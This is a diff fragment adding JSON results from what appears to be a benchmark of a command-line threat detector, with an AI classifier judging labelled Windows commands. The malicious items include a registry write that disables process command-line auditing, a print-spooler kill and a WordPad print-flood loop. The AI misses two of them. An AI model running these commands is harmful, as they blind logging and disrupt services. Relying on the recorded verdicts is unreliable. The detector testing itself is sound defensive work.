+  {
+   "id": "hold-m045",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "powershell.exe",
+     "start",
+     "wordpad.exe"
+    ],
+    "detail": null,
+    "seconds": 13.047,
+    "model_input": "powershell.exe -Command \"cmd /c \\\"for /l %x in (1,1,75) do start wordpad.exe /p C:\\ProgramData\\Tools\\pkgnote.txt\\\" | out-null\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m050",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 9.844,
+    "model_input": "powershell.exe -Command \"New-ItemProperty -Path \\\"HKLM:Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\Audit\\\" -Name \\\"ProcessCreationIncludeCmdLine_Enabled\\\" -Value 0 -PropertyType DWORD -Force -ErrorAction Ignore\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b047",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.188,
+    "model_input": "powershell.exe -NoProfile -Command \"Get-Service | Where-Object Status -eq 'Stopped' | Export-Csv C:\\Reports\\stopped.csv\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b034",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.36,
+    "model_input": "tar -xf D:\\Downloads\\tools.zip -C D:\\Tools"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b028",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.203,
+    "model_input": "powercfg /batteryreport /output C:\\Reports\\battery.html"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b036",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.796,
+    "model_input": "powershell.exe -Command \"Test-NetConnection fileserver01.corp.example.com -Port 445\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b012",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.0,
+    "model_input": "chkdsk C: /scan"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b026",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.531,
+    "model_input": "robocopy D:\\Projects \\\\[HOST_1]\\backup\\Projects /MIR /R:2 /W:5 /LOG:C:\\Logs\\robocopy.log"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m052",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.953,
+    "model_input": "taskkill.exe /f /im spoolsv.exe"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  }
+ ]
+}
